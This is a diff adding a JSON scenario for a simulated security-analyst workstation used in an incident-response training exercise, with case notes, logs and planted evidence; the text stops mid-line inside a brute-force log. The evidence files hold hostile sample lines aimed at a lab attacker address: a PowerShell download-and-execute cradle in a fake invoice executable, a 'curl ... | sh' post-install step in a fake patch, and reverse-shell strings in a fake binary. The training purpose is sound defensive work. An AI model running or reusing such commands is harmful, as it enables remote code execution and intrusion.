@@ -1,0 +1,809 @@
+{
+ "slug": "analyst-ws",
+ "hostname": "analyst-ws",
+ "title": "Analyst workstation",
+ "user": {
+  "name": "trainee",
+  "uid": 1000,
+  "gid": 1000,
+  "home": "/home/trainee",
+  "groups": [
+   [
+    "trainee",
+    1000
+   ],
+   [
+    "adm",
+    4
+   ]
+  ]
+ },
+ "os": {
+  "name": "CyberGuard OS",
+  "version": "1.0 (Training)",
+  "kernel": "6.8.0-cgos"
+ },
+ "motd": "Welcome to CyberGuard OS 1.0 (Training) on analyst-ws\n\n  * Everything here is simulated: no command touches your computer or the internet.\n  * Lab network: 10.10.20.0/24  (shop.lab, blog.lab, portal.lab)\n  * New here? Type  help  then  cat README.txt\n  * Stuck on a Field Guide challenge? Type  cg hint\n\nLast login: Sat Nov 21 18:42:10 2026 from 10.10.20.1\n",
+ "processes": [
+  {
+   "user": "root",
+   "pid": 1,
+   "cpu": "0.0",
+   "mem": "0.3",
+   "start": "09:00",
+   "command": "/sbin/init"
+  },
+  {
+   "user": "root",
+   "pid": 598,
+   "cpu": "0.0",
+   "mem": "0.2",
+   "start": "09:00",
+   "command": "/lib/systemd/systemd-resolved"
+  },
+  {
+   "user": "syslog",
+   "pid": 601,
+   "cpu": "0.0",
+   "mem": "0.1",
+   "start": "09:00",
+   "command": "/usr/sbin/rsyslogd -n"
+  },
+  {
+   "user": "root",
+   "pid": 640,
+   "cpu": "0.0",
+   "mem": "0.1",
+   "start": "09:00",
+   "command": "/usr/sbin/cron -f"
+  },
+  {
+   "user": "root",
+   "pid": 702,
+   "cpu": "0.0",
+   "mem": "0.2",
+   "start": "09:00",
+   "command": "/usr/sbin/cupsd -l"
+  },
+  {
+   "user": "root",
+   "pid": 812,
+   "cpu": "0.0",
+   "mem": "0.1",
+   "start": "09:00",
+   "command": "sshd: /usr/sbin/sshd -D"
+  },
+  {
+   "user": "trainee",
+   "pid": 1186,
+   "cpu": "0.0",
+   "mem": "0.2",
+   "start": "18:42",
+   "command": "/lib/systemd/systemd --user"
+  },
+  {
+   "user": "trainee",
+   "pid": 1290,
+   "cpu": "0.0",
+   "mem": "0.1",
+   "start": "18:42",
+   "command": "-bash"
+  },
+  {
+   "user": "trainee",
+   "pid": 3312,
+   "cpu": "2.1",
+   "mem": "0.4",
+   "start": "21:47",
+   "command": "/home/trainee/.cache/kworker-upd --silent"
+  },
+  {
+   "user": "trainee",
+   "pid": 3388,
+   "cpu": "0.0",
+   "mem": "0.0",
+   "start": "10:15",
+   "command": "ps aux"
+  }
+ ],
+ "files": {
+  "/": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/bin": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/bin/README": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "On this system /bin and /usr/bin hold the programs. CyberGuard OS keeps its commands in /usr/bin.\n"
+  },
+  "/dev": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/dev/null": {
+   "type": "file",
+   "mode": "666",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "",
+   "kind": "character special (1/3)"
+  },
+  "/etc": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/etc/crontab": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "SHELL=/bin/sh\n# m h dom mon dow user  command\n17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly\n"
+  },
+  "/etc/group": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "root:x:0:\nadm:x:4:syslog,trainee\nshadow:x:42:\nsyslog:x:110:\ntrainee:x:1000:\n"
+  },
+  "/etc/hostname": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "analyst-ws\n"
+  },
+  "/etc/hosts": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "127.0.0.1       localhost\n127.0.1.1       analyst-ws\n\n# CyberGuard lab network 10.10.20.0/24\n10.10.20.1      gateway.lab\n10.10.20.10     shop.lab www.shop.lab\n10.10.20.11     blog.lab\n10.10.20.12     portal.lab\n10.10.20.53     dns.lab\n"
+  },
+  "/etc/os-release": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "NAME=\"CyberGuard OS\"\nVERSION=\"1.0 (Training)\"\nID=cgos\nID_LIKE=ubuntu debian\nPRETTY_NAME=\"CyberGuard OS 1.0 (Training)\"\nHOME_URL=\"http://127.0.0.1:8000/lab/terminal\"\n"
+  },
+  "/etc/passwd": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nsyslog:x:104:110::/home/syslog:/usr/sbin/nologin\nsshd:x:105:65534::/run/sshd:/usr/sbin/nologin\ntrainee:x:1000:1000:CyberGuard Trainee,,,:/home/trainee:/bin/bash\n"
+  },
+  "/etc/resolv.conf": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "# Lab DNS server\nnameserver 10.10.20.53\nsearch lab\n"
+  },
+  "/etc/shadow": {
+   "type": "file",
+   "mode": "640",
+   "owner": "root",
+   "group": "shadow",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "root:$y$j9T$Qm3p1lYb0cN2xE7r$Zk9vS1a7GfLr4oPq0mN2bVc8xYz6TqW3eR5uI1oP9aS:20410:0:99999:7:::\ntrainee:$y$j9T$aX8sL2pQ9vB4nM1z$H6kJ3fD8sA2qW9eR4tY7uI1oP5aS3dF6gH9jK2lZ8xC:20410:0:99999:7:::\n"
+  },
+  "/etc/ssh": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/etc/ssh/sshd_config": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "# Analyst workstation SSH server\nPort 22\nPermitRootLogin no\nPasswordAuthentication no\nPubkeyAuthentication yes\nMaxAuthTries 3\n"
+  },
+  "/home": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/home/trainee": {
+   "type": "dir",
+   "mode": "750",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T21:47:10"
+  },
+  "/home/trainee/.analyst_notes": {
+   "type": "file",
+   "mode": "600",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-20T17:55:00",
+   "content": "Handover notes from Arjun (previous analyst) - not for the case file\n\n* shop.lab: the web team left an old admin backup online. robots.txt tells search engines\n  to skip it, which of course tells attackers exactly where to look. Raised it twice. Still there.\n* The POS patch installer in evidence/ came from an email, not from IT. Check its hash.\n* Something on this workstation was slow on Saturday night. Did not have time to look.\n"
+  },
+  "/home/trainee/.bashrc": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "# ~/.bashrc\nalias ll='ls -alF'\nexport HISTSIZE=1000\n"
+  },
+  "/home/trainee/.cache": {
+   "type": "dir",
+   "mode": "700",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T21:47:10"
+  },
+  "/home/trainee/.cache/kworker-upd": {
+   "type": "file",
+   "mode": "755",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T21:47:10",
+   "content": "ELF\u0002\u0001\u0001\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0002\u0000>\u0000\u0001\u0000\u0000\u0000\u0010\u0010@\u0000\u0000\u0000\u0000\u0000@\u0000\u0000\u0000\u0000\u0000\u0000\u0000HåHì\u0010è\u0000\u0000\u0000\u0000kworker-upd\u0000--silent\u0000\u0000/bin/sh -i\u0000\u0000\u0000connect\u0000socket\u0000dup2\u0000execve\u0000\u000010.10.20.66\u0000\u0000\u0011\u000f4444\u0000\u0000reconnect in %d s\u0000\u0000~/.config/systemd/user/kworker-upd.service\u0000\u0000\u0000Ã\u0000",
+   "binary": true,
+   "kind": "ELF 64-bit LSB executable, x86-64, statically linked, stripped"
+  },
+  "/home/trainee/.profile": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "# ~/.profile\n[ -f ~/.bashrc ] && . ~/.bashrc\n"
+  },
+  "/home/trainee/README.txt": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T18:40:00",
+   "content": "Welcome to CyberGuard OS, trainee.\n\nThis is analyst-ws, a security analyst's workstation. It is a simulation: every command runs\ninside CyberGuard, so you cannot break your own computer, and nothing reaches the internet.\n\nStart here\n  ls                 see what is in a folder\n  cd notes           go into a folder (cd .. goes back up, cd alone goes home)\n  cat FILE           read a file\n  man COMMAND        the manual of any command, with examples\n  help               every command this machine has\n\nYour case\n  A case has been assigned to you. The case file is in the notes folder.\n  The Field Guide next to this terminal turns the investigation into challenges.\n  Stuck? Type  cg hint\n\nMade a mess? Type  cg reset  to put the machine back the way it was.\n"
+  },
+  "/home/trainee/evidence": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00"
+  },
+  "/home/trainee/evidence/Invoice_Nov.pdf": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00",
+   "content": "MZ\u0000\u0003\u0000\u0000\u0000\u0004\u0000\u0000\u0000ÿÿ\u0000\u0000¸\u0000\u0000\u0000\u0000\u0000\u0000\u0000@\u0000\u0000\u0000\u000e\u001fº\u000e\u0000´\tÍ!¸\u0001LÍ!This program cannot be run in DOS mode.\r\r\n$\u0000\u0000\u0000\u0000\u0000\u0000PE\u0000\u0000L\u0001\u0005\u0000âÁg\u0000\u0000\u0000\u0000.text\u0000\u0000\u0000¦Ô\u0000\u0000\u0000\u0010\u0000\u0000.rdata\u0000\u0000:\u0000\u0000.data\u0000\u0000\u0000ð\u0011\u0000\u0000Ó\u0012Äè\u0000\u0000\u0000\u0000ÿ\u0015KERNEL32.dll\u0000\u0000CreateProcessW\u0000WinExec\u0000\u0000WININET.dll\u0000InternetOpenA\u0000InternetOpenUrlA\u0000\u0000\u0013ìMozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)\u0000\u0000\u0000http://10.10.20.66:8080/stage2.ps1\u0000\u0000powershell.exe -nop -w hidden -c \"iex(New-Object Net.WebClient).DownloadString('http://10.10.20.66:8080/stage2.ps1')\"\u0000\u0000Global\\InvUpdMutex\u0000è\u0003\u0000\u000010.10.20.66\u0000\u0000\u0000\u0011\u000f4444\u0000Invoice_Nov.pdf\u0000Adobe Acrobat Document\u0000\u0000\u0000£±Â\u0000",
+   "binary": true,
+   "kind": "PE32 executable (GUI) Intel 80386, for MS Windows, 5 sections"
+  },
+  "/home/trainee/evidence/README.txt": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00",
+   "content": "Evidence collected for case CG-1123 (copies; originals are with the IT admin)\n  Invoice_Nov.pdf     attachment from an email Neha received on 19 Nov\n  message.b64         text found in portal.lab's /tmp after the break-in\n  installer.bin       'POS patch' that arrived by email, with the hash list SHA256SUMS\n  hosts.original      portal.lab's /etc/hosts from last month's backup\n  portal-hosts        portal.lab's /etc/hosts as it is now\n"
+  },
+  "/home/trainee/evidence/SHA256SUMS": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00",
+   "content": "9c96299c147c1ef99346528434b55eaf70175ac70f3567627f91f010df21d201  installer.bin\n"
+  },
+  "/home/trainee/evidence/hosts.original": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00",
+   "content": "127.0.0.1       localhost\n127.0.1.1       portal\n10.10.20.10     shop.lab\n10.10.20.53     dns.lab\n10.10.20.10     updates.shop.lab\n"
+  },
+  "/home/trainee/evidence/installer.bin": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00",
+   "content": "ShopKart Point-of-Sale Patch Installer v2.4.1\nbuild=2026.11.10 signer=ShopKart IT\npayload=pos-patch-2.4.1.tar\npost_install=curl -s http://10.10.20.66:8080/k | sh\n",
+   "binary": true,
+   "kind": "data"
+  },
+  "/home/trainee/evidence/message.b64": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00",
+   "content": "W2V4ZmlsXSAyMDI2LTExLTE5IDAyOjAzIElTVApob3N0PXBvcnRhbC5sYWIgdXNlcj1uZWhhIGFj\nY2Vzcz1vawpuZXh0IHRhcmdldDogc2hvcC5sYWIgbXlzcWwgMzMwNiAob3BlbiB0byB0aGUgd2hv\nbGUgbmV0d29yaykK\n"
+  },
+  "/home/trainee/evidence/portal-hosts": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T19:05:00",
+   "content": "127.0.0.1       localhost\n127.0.1.1       portal\n10.10.20.10     shop.lab\n10.10.20.53     dns.lab\n10.10.20.66     updates.shop.lab\n"
+  },
+  "/home/trainee/notes": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T18:50:00"
+  },
+  "/home/trainee/notes/case-CG-1123.txt": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-19T09:40:00",
+   "content": "CASE CG-1123 - Suspicious activity across ShopKart systems\nPriority: HIGH        Opened: Thu 19 Nov 2026 09:40 IST        Assigned to: trainee\n\nSummary\n  The IT admin found hundreds of failed logins on the staff portal (portal.lab) overnight,\n  followed by one successful login for Neha, who was asleep. Other systems may be involved.\n\nQuestions to answer\n  1. Was portal.lab attacked? From which address? Did the attacker get in?\n  2. Was the online shop (shop.lab) attacked as well? How?\n  3. Is the blog (blog.lab) being used to attack visitors?\n  4. What are the files in ~/evidence, really?\n  5. Which hosts are on the lab network, and is anything exposed that should not be?\n\nWhere to look\n  /var/log/auth.log           portal.lab logins\n  /var/log/shop/access.log    shop.lab web requests\n  /var/log/blog/comments.log  blog.lab comments\n  ~/evidence/                 files collected from staff computers\n\nRules of engagement\n  Investigate only the lab network 10.10.20.0/24. Work on copies of evidence, never the originals.\n  Write what you find in ~/notes/findings.txt  (echo \"...\" >> ~/notes/findings.txt)\n"
+  },
+  "/home/trainee/notes/todo.txt": {
+   "type": "file",
+   "mode": "644",
+   "owner": "trainee",
+   "group": "trainee",
+   "mtime": "2026-11-21T18:50:00",
+   "content": "- read the case file\n- check auth.log for the portal attack\n- ask the web team about old files left on shop.lab\n- verify the POS patch before installing it!\n"
+  },
+  "/opt": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/root": {
+   "type": "dir",
+   "mode": "700",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/root/.bashrc": {
+   "type": "file",
+   "mode": "600",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "# root's settings\n"
+  },
+  "/srv": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/tmp": {
+   "type": "dir",
+   "mode": "1777",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-22T08:00:00"
+  },
+  "/usr": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/usr/bin": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/var": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/var/log": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/var/log/README": {
+   "type": "file",
+   "mode": "644",
+   "owner": "root",
+   "group": "root",
+   "mtime": "2026-11-01T09:00:00",
+   "content": "Logs on this workstation\n  auth.log            logins on portal.lab (forwarded here, like a SIEM collector does)\n  syslog              system messages of this workstation, analyst-ws\n  shop/access.log     every web request to shop.lab (nginx, 'combined' format)\n  shop/error.log      errors from shop.lab's application\n  blog/comments.log   comments posted on blog.lab\n"
+  },
+  "/var/log/auth.log": {
+   "type": "file",
+   "mode": "640",
+   "owner": "syslog",
+   "group": "adm",
+   "mtime": "2026-11-19T10:30:00",
+   "content": "Nov 18 06:17:01 portal CRON[3000]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 06:17:02 portal CRON[3000]: pam_unix(cron:session): session closed for user root\nNov 18 07:17:01 portal CRON[3007]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 07:17:02 portal CRON[3007]: pam_unix(cron:session): session closed for user root\nNov 18 08:17:01 portal CRON[3014]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 08:17:02 portal CRON[3014]: pam_unix(cron:session): session closed for user root\nNov 18 09:17:01 portal CRON[3021]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 09:17:02 portal CRON[3021]: pam_unix(cron:session): session closed for user root\nNov 18 10:17:01 portal CRON[3028]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 10:17:02 portal CRON[3028]: pam_unix(cron:session): session closed for user root\nNov 18 10:18:43 portal sshd[1700]: Failed password for rahul from 198.51.100.8 port 54733 ssh2\nNov 18 10:18:52 portal sshd[1700]: Accepted password for rahul from 198.51.100.8 port 54734 ssh2\nNov 18 10:18:52 portal sshd[1700]: pam_unix(sshd:session): session opened for user rahul(uid=1003) by (uid=0)\nNov 18 10:57:52 portal sshd[1700]: pam_unix(sshd:session): session closed for user rahul\nNov 18 11:17:01 portal CRON[3035]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 11:17:02 portal CRON[3035]: pam_unix(cron:session): session closed for user root\nNov 18 12:17:01 portal CRON[3042]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 12:17:02 portal CRON[3042]: pam_unix(cron:session): session closed for user root\nNov 18 13:17:01 portal CRON[3049]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 13:17:02 portal CRON[3049]: pam_unix(cron:session): session closed for user root\nNov 18 14:13:25 portal sshd[2015]: Accepted password for neha from 100.64.20.15 port 51392 ssh2\nNov 18 14:13:25 portal sshd[2015]: pam_unix(sshd:session): session opened for user neha(uid=1001) by (uid=0)\nNov 18 14:17:01 portal CRON[3056]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 14:17:02 portal CRON[3056]: pam_unix(cron:session): session closed for user root\nNov 18 14:32:32 portal sshd[2825]: Accepted password for priya from 192.0.2.71 port 43363 ssh2\nNov 18 14:32:32 portal sshd[2825]: pam_unix(sshd:session): session opened for user priya(uid=1002) by (uid=0)\nNov 18 14:51:24 portal sshd[2551]: Accepted password for neha from 100.64.20.15 port 42500 ssh2\nNov 18 14:51:24 portal sshd[2551]: pam_unix(sshd:session): session opened for user neha(uid=1001) by (uid=0)\nNov 18 15:04:24 portal sshd[2551]: pam_unix(sshd:session): session closed for user neha\nNov 18 15:17:01 portal CRON[3063]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 15:17:02 portal CRON[3063]: pam_unix(cron:session): session closed for user root\nNov 18 15:20:25 portal sshd[2015]: pam_unix(sshd:session): session closed for user neha\nNov 18 15:37:32 portal sshd[2825]: pam_unix(sshd:session): session closed for user priya\nNov 18 15:57:37 portal sshd[2635]: Accepted password for arjun from 192.0.2.34 port 56333 ssh2\nNov 18 15:57:37 portal sshd[2635]: pam_unix(sshd:session): session opened for user arjun(uid=1004) by (uid=0)\nNov 18 16:17:01 portal CRON[3070]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 16:17:02 portal CRON[3070]: pam_unix(cron:session): session closed for user root\nNov 18 16:32:37 portal sshd[2635]: pam_unix(sshd:session): session closed for user arjun\nNov 18 16:48:41 portal sshd[2701]: Failed password for rahul from 198.51.100.8 port 54452 ssh2\nNov 18 16:48:49 portal sshd[2701]: Accepted password for rahul from 198.51.100.8 port 54453 ssh2\nNov 18 16:48:49 portal sshd[2701]: pam_unix(sshd:session): session opened for user rahul(uid=1003) by (uid=0)\nNov 18 17:01:49 portal sshd[2701]: pam_unix(sshd:session): session closed for user rahul\nNov 18 17:17:01 portal CRON[3077]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 17:17:02 portal CRON[3077]: pam_unix(cron:session): session closed for user root\nNov 18 17:34:09 portal sshd[2089]: Failed password for neha from 100.64.20.15 port 54988 ssh2\nNov 18 17:34:18 portal sshd[2089]: Accepted password for neha from 100.64.20.15 port 54989 ssh2\nNov 18 17:34:18 portal sshd[2089]: pam_unix(sshd:session): session opened for user neha(uid=1001) by (uid=0)\nNov 18 17:51:48 portal sshd[2729]: Accepted password for arjun from 192.0.2.34 port 56090 ssh2\nNov 18 17:51:48 portal sshd[2729]: pam_unix(sshd:session): session opened for user arjun(uid=1004) by (uid=0)\nNov 18 18:17:01 portal CRON[3084]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 18:17:02 portal CRON[3084]: pam_unix(cron:session): session closed for user root\nNov 18 18:19:01 portal sshd[2255]: Accepted password for arjun from 192.0.2.34 port 51912 ssh2\nNov 18 18:19:01 portal sshd[2255]: pam_unix(sshd:session): session opened for user arjun(uid=1004) by (uid=0)\nNov 18 18:27:18 portal sshd[2089]: pam_unix(sshd:session): session closed for user neha\nNov 18 18:32:01 portal sshd[2255]: pam_unix(sshd:session): session closed for user arjun\nNov 18 18:32:48 portal sshd[2729]: pam_unix(sshd:session): session closed for user arjun\nNov 18 18:35:26 portal sshd[2672]: Accepted password for rahul from 198.51.100.8 port 57950 ssh2\nNov 18 18:35:26 portal sshd[2672]: pam_unix(sshd:session): session opened for user rahul(uid=1003) by (uid=0)\nNov 18 19:17:01 portal CRON[3091]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 19:17:02 portal CRON[3091]: pam_unix(cron:session): session closed for user root\nNov 18 19:32:26 portal sshd[2672]: pam_unix(sshd:session): session closed for user rahul\nNov 18 20:17:01 portal CRON[3098]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 20:17:02 portal CRON[3098]: pam_unix(cron:session): session closed for user root\nNov 18 21:17:01 portal CRON[3105]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 21:17:02 portal CRON[3105]: pam_unix(cron:session): session closed for user root\nNov 18 22:03:11 portal sshd[4410]: Failed password for root from 192.0.2.200 port 41000 ssh2\nNov 18 22:03:34 portal sshd[4411]: Failed password for root from 192.0.2.200 port 41013 ssh2\nNov 18 22:04:14 portal sshd[4412]: Failed password for root from 192.0.2.200 port 41026 ssh2\nNov 18 22:04:56 portal sshd[4413]: Failed password for root from 192.0.2.200 port 41039 ssh2\nNov 18 22:05:30 portal sshd[4414]: Failed password for root from 192.0.2.200 port 41052 ssh2\nNov 18 22:06:11 portal sshd[4415]: Failed password for root from 192.0.2.200 port 41065 ssh2\nNov 18 22:06:46 portal sshd[4416]: Failed password for root from 192.0.2.200 port 41078 ssh2\nNov 18 22:07:28 portal sshd[4417]: Failed password for root from 192.0.2.200 port 41091 ssh2\nNov 18 22:08:05 portal sshd[4418]: Failed password for root from 192.0.2.200 port 41104 ssh2\nNov 18 22:17:01 portal CRON[3112]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 22:17:02 portal CRON[3112]: pam_unix(cron:session): session closed for user root\nNov 18 23:17:01 portal CRON[3119]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 18 23:17:02 portal CRON[3119]: pam_unix(cron:session): session closed for user root\nNov 19 00:17:01 portal CRON[3126]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 00:17:02 portal CRON[3126]: pam_unix(cron:session): session closed for user root\nNov 19 01:17:01 portal CRON[3133]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 01:17:02 portal CRON[3133]: pam_unix(cron:session): session closed for user root\nNov 19 01:40:03 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50008 ssh2\nNov 19 01:40:05 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50009 ssh2\nNov 19 01:40:08 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50010 ssh2\nNov 19 01:40:11 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50011 ssh2\nNov 19 01:40:14 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50012 ssh2\nNov 19 01:40:17 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50013 ssh2\nNov 19 01:40:20 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50014 ssh2\nNov 19 01:40:23 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50015 ssh2\nNov 19 01:40:26 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50016 ssh2\nNov 19 01:40:29 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50017 ssh2\nNov 19 01:40:31 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50018 ssh2\nNov 19 01:40:34 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50019 ssh2\nNov 19 01:40:36 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50020 ssh2\nNov 19 01:40:38 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50021 ssh2\nNov 19 01:40:41 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50022 ssh2\nNov 19 01:40:43 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50023 ssh2\nNov 19 01:40:45 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50024 ssh2\nNov 19 01:40:47 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50025 ssh2\nNov 19 01:40:50 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50026 ssh2\nNov 19 01:40:53 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50027 ssh2\nNov 19 01:40:56 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50028 ssh2\nNov 19 01:40:58 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50029 ssh2\nNov 19 01:41:01 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50030 ssh2\nNov 19 01:41:04 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50031 ssh2\nNov 19 01:41:06 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50032 ssh2\nNov 19 01:41:08 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50033 ssh2\nNov 19 01:41:11 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50034 ssh2\nNov 19 01:41:14 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50035 ssh2\nNov 19 01:41:17 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50036 ssh2\nNov 19 01:41:20 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50037 ssh2\nNov 19 01:41:23 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50038 ssh2\nNov 19 01:41:25 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50039 ssh2\nNov 19 01:41:28 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50040 ssh2\nNov 19 01:41:31 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50041 ssh2\nNov 19 01:41:33 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50042 ssh2\nNov 19 01:41:36 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50043 ssh2\nNov 19 01:41:38 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50044 ssh2\nNov 19 01:41:41 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50045 ssh2\nNov 19 01:41:43 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50046 ssh2\nNov 19 01:41:46 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50047 ssh2\nNov 19 01:41:49 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50048 ssh2\nNov 19 01:41:52 portal sshd[2214]: Failed 